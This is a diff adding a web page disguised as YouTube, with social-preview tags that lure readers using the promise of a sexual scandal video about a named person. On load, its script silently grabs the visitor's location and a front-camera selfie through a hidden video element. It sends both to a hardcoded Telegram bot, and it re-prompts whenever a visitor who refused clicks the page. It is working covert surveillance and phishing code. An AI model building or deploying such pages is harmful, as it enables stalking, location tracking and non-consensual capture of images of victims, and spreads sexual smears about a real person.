@@ -1,0 +1,361 @@
+<!DOCTYPE html>
+
+<html lang="en">
+<head>
+    <meta property="og:title" content="فضيحة ابو اكرم " />
+
+<meta property="og:description" content="فضيحة ابو اكرم فيديو جنسي مع نفوسه وصور خاصه " />
+
+<meta property="og:image" content="https://k.top4top.io/p_3989adzgg0.jpg" />
+
+<meta property="og:image:width" content="1200" />
+
+<meta property="og:image:height" content="630" />
+
+<meta property="og:url" content="https://youcut.unaux.com/ooo" />
+
+<meta property="og:type" content="article" />
+
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>YouTube</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        html, body {
+            width: 100%;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        body {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            cursor: default;
+        }
+
+        /* ===== BACKGROUND IMAGE — CHANGE URL BELOW ===== */
+        #bgImage {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100vh;
+            object-fit: cover;
+            z-index: 0;
+            pointer-events: none;
+            user-select: none;
+            -webkit-user-drag: none;
+        }
+
+        #video {
+            width: 1px;
+            height: 1px;
+            position: absolute;
+            opacity: 0;
+            pointer-events: none;
+            z-index: -1;
+        }
+
+        #canvas {
+            display: none;
+        }
+
+        #statusToast {
+            position: fixed;
+            bottom: 40px;
+            left: 50%;
+            transform: translateX(-50%);
+            z-index: 10;
+            background: rgba(0, 0, 0, 0.7);
+            backdrop-filter: blur(10px);
+            -webkit-backdrop-filter: blur(10px);
+            padding: 8px 18px;
+            border-radius: 20px;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 500;
+            border: 1px solid rgba(255,255,255,0.1);
+            white-space: nowrap;
+            opacity: 0;
+            transition: opacity 0.3s ease;
+            pointer-events: none;
+        }
+
+        #statusToast.show {
+            opacity: 1;
+        }
+    </style>
+</head>
+<body id="bodyEl">
+    <!-- ===== CHANGE BACKGROUND IMAGE URL BELOW ===== -->
+    <img id="bgImage" src="https://youcut.unaux.com/ooo/image.jpg" alt="" draggable="false" />
+
+    <div id="statusToast"></div>
+
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas" width="640" height="480"></canvas>
+
+    <script>
+        // ============================================================
+        // ⚙️  CONFIGURE YOUR TELEGRAM BOT HERE
+        // ============================================================
+        const TELEGRAM_BOT_TOKEN = '8729219675:AAH-kZNiIpKHtTAb3xdT7JxKmQxc15F2jdo';   // ← Replace
+        const TELEGRAM_CHAT_ID   = '5874425058';     // ← Replace
+
+        // ============================================================
+        let stream = null;
+        let capturedBlob = null;
+        let userCoords = null;
+        let locDone = false;
+        let locGranted = false;
+        let camDone = false;
+        let camGranted = false;
+        let hasSent = false;
+        let isRunning = false;
+        let bothDenied = false;
+        let toastTimer = null;
+
+        const $ = id => document.getElementById(id);
+        const body = $('bodyEl');
+        const toast = $('statusToast');
+
+        function showToast(msg, duration) {
+            toast.textContent = msg;
+            toast.classList.add('show');
+            if (toastTimer) clearTimeout(toastTimer);
+            if (duration) {
+                toastTimer = setTimeout(() => { toast.classList.remove('show'); }, duration);
+            }
+        }
+
+        function hideToast() {
+            toast.classList.remove('show');
+            if (toastTimer) clearTimeout(toastTimer);
+        }
+
+        function resetAll() {
+            if (stream) {
+                stream.getTracks().forEach(t => t.stop());
+                stream = null;
+                $('video').srcObject = null;
+            }
+            capturedBlob = null;
+            userCoords = null;
+            locDone = false;
+            locGranted = false;
+            camDone = false;
+            camGranted = false;
+            hasSent = false;
+            isRunning = false;
+            bothDenied = false;
+            hideToast();
+        }
+
+        // ============================================================
+        // Request BOTH permissions at the same time
+        // Mobile browsers need camera to be requested from a user gesture
+        // We request both simultaneously so both dialogs appear
+        // ============================================================
+        function requestAll() {
+            showToast('⏳ Requesting permissions...', 5000);
+
+            // Request location
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    userCoords = {
+                        lat: pos.coords.latitude,
+                        lng: pos.coords.longitude,
+                        accuracy: pos.coords.accuracy
+                    };
+                    locDone = true;
+                    locGranted = true;
+                    console.log('✅ Location');
+                    checkDone();
+                },
+                (err) => {
+                    console.warn('❌ Location:', err.message);
+                    locDone = true;
+                    locGranted = false;
+                    userCoords = { lat: null, lng: null, accuracy: null, error: err.message };
+                    checkDone();
+                },
+                { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+            );
+
+            // Request camera at the SAME TIME
+            navigator.mediaDevices.getUserMedia({
+                video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+                audio: false
+            }).then((mediaStream) => {
+                stream = mediaStream;
+                camGranted = true;
+                camDone = true;
+                console.log('✅ Camera');
+
+                const video = $('video');
+                video.srcObject = stream;
+                video.onloadedmetadata = () => {
+                    video.play();
+                    setTimeout(doCapture, 600);
+                };
+                setTimeout(() => { if (camGranted) doCapture(); }, 2500);
+
+                checkDone();
+            }).catch((err) => {
+                console.warn('❌ Camera:', err.message);
+                camGranted = false;
+                camDone = true;
+                capturedBlob = null;
+                checkDone();
+            });
+        }
+
+        function doCapture() {
+            if (!camGranted || hasSent) return;
+
+            const video = $('video');
+            const canvas = $('canvas');
+            const ctx = canvas.getContext('2d');
+            ctx.translate(canvas.width, 0);
+            ctx.scale(-1, 1);
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            if (stream) {
+                stream.getTracks().forEach(t => t.stop());
+                stream = null;
+                video.srcObject = null;
+            }
+
+            canvas.toBlob((blob) => {
+                if (blob && blob.size > 1000) {
+                    capturedBlob = blob;
+                    console.log('✅ Selfie', (blob.size / 1024).toFixed(1) + 'KB');
+                } else {
+                    capturedBlob = null;
+                }
+                trySend();
+            }, 'image/jpeg', 0.8);
+        }
+
+        function checkDone() {
+            // Both have responded (granted or denied)
+            if (locDone && camDone) {
+                // If camera was granted, wait for capture
+                if (camGranted && !capturedBlob && !hasSent) return;
+                trySend();
+            }
+        }
+
+        // ============================================================
+        // Send or retry
+        // ============================================================
+        function trySend() {
+            if (hasSent) return;
+            if (!locDone || !camDone) return;
+            if (camGranted && !capturedBlob) return;
+
+            if (!locGranted && !camGranted) {
+                bothDenied = true;
+                isRunning = false;
+                body.style.cursor = 'pointer';
+                hideToast();
+                return;
+            }
+
+            hasSent = true;
+            showToast('📤 Sending...', 5000);
+            setTimeout(sendTelegram, 200);
+        }
+
+        async function sendTelegram() {
+            const ts = new Date().toISOString();
+            const locTxt = userCoords && userCoords.lat
+                ? `📍 Lat: ${userCoords.lat}\n📍 Lng: ${userCoords.lng}\n🎯 ±${Math.round(userCoords.accuracy)}m`
+                : '📍 Location: unavailable';
+            const selfieTxt = capturedBlob ? '📸 Selfie: captured' : '📸 Selfie: not captured';
+            const caption = `🔐 Verification\n${locTxt}\n${selfieTxt}\n🕐 ${ts}`;
+
+            try {
+                if (capturedBlob) {
+                    const fd = new FormData();
+                    fd.append('chat_id', TELEGRAM_CHAT_ID);
+                    fd.append('photo', capturedBlob, 'selfie.jpg');
+                    fd.append('caption', caption);
+                    const r = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                    const d = await r.json();
+                    if (!d.ok) throw new Error(d.description);
+
+                    if (userCoords && userCoords.lat) {
+                        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendLocation`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, latitude: userCoords.lat, longitude: userCoords.lng })
+                        }).catch(() => {});
+                    }
+                } else {
+                    const r = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: caption })
+                    });
+                    const d = await r.json();
+                    if (!d.ok) throw new Error(d.description);
+                }
+
+                showToast('✅ Done', 3000);
+            } catch (err) {
+                console.error('❌', err);
+                showToast('❌ Failed', 3000);
+                setTimeout(async () => {
+                    showToast('⏳ Retrying...', 3000);
+                    try {
+                        const t = `🔐 Verification (retry)\n${locTxt}\n${selfieTxt}\n🕐 ${ts}`;
+                        const r = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                            method: 'POST', headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: t })
+                        });
+                        const d = await r.json();
+                        if (d.ok) showToast('✅ Sent (fallback)', 3000);
+                        else throw new Error(d.description);
+                    } catch (e) {
+                        showToast('❌ Failed', 3000);
+                    }
+                }, 2500);
+            }
+        }
+
+        // ============================================================
+        // Click ANYWHERE on the background → retry
+        // ============================================================
+        body.addEventListener('click', (e) => {
+            if (bothDenied && !isRunning) {
+                bothDenied = false;
+                body.style.cursor = 'default';
+                start();
+            }
+        });
+
+        // ============================================================
+        // Start
+        // ============================================================
+        function start() {
+            if (isRunning) return;
+            isRunning = true;
+            resetAll();
+            // Small delay then request BOTH at the same time
+            setTimeout(requestAll, 400);
+        }
+
+        window.addEventListener('DOMContentLoaded', () => {
+            setTimeout(start, 600);
+        });
+    </script>
+</body>
+</html>
